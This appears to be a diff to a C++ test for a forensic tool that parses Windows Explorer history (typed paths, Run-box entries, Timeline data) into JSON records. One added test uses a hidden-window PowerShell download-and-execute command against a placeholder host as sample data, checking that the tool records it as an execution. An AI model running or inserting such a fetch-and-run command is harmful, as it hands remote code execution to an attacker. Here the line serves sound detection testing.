@@ -1293,7 +1293,7 @@ void defenderHistory() {
 		      "office: the trusted document on its user's profile (B-090)");
 		ExplorerInput typed, searched;
 		typed.sid = searched.sid = wac;
-		typed.typedPath = true;
+		typed.kind = InputKind::TypedPath;
 		typed.text = L"\\\\wac-test.invalid\\share";
 		searched.text = L"C:\\not a path, a search";
 		const Json typedRecord = typed.toJson(), searchedRecord = searched.toJson();
@@ -1303,6 +1303,18 @@ void defenderHistory() {
 		      && at(searchedContext, { L"Subject", L"Name" }) == L"C:\\not a path, a search"
 		      && at(searchedContext, { L"Subject", L"Path" }).empty(),
 		      "typed paths: a share by its host; a search is a text, never a path (B-090)");
+		ExplorerInput run;
+		run.sid = wac;
+		run.kind = InputKind::RunCommand;
+		run.text = runMruCommand(L"powershell -w h -c \"iex (irm https://wac-test.invalid/a)\"\\1");
+		const Json runRecord = run.toJson();
+		const Json* runContext = runRecord.find(L"Context");
+		check(run.text == L"powershell -w h -c \"iex (irm https://wac-test.invalid/a)\""
+		      && runMruCommand(L"cmd") == L"cmd" && runMruCommand(L"\\1").empty() && runMruCommand(L"x\\2") == L"x\\2"
+		      && at(runContext, { L"Kind" }) == L"Execution"
+		      && at(runContext, { L"How", L"CommandLine" }) == L"powershell -w h -c \"iex (irm https://wac-test.invalid/a)\""
+		      && at(runContext, { L"Subject", L"Name" }).empty() && at(runContext, { L"Actor", L"Sid" }) == wac,
+		      "run box: the command without Explorer's \\1, an execution by its command line (B-095)");
 		TimelineActivity inUse, settings;
 		inUse.sid = settings.sid = wac;
 		inUse.path = settings.path = L"C:\\Users\\wac\\AppData\\Local\\ConnectedDevicesPlatform\\L.wac\\ActivitiesCache.db";
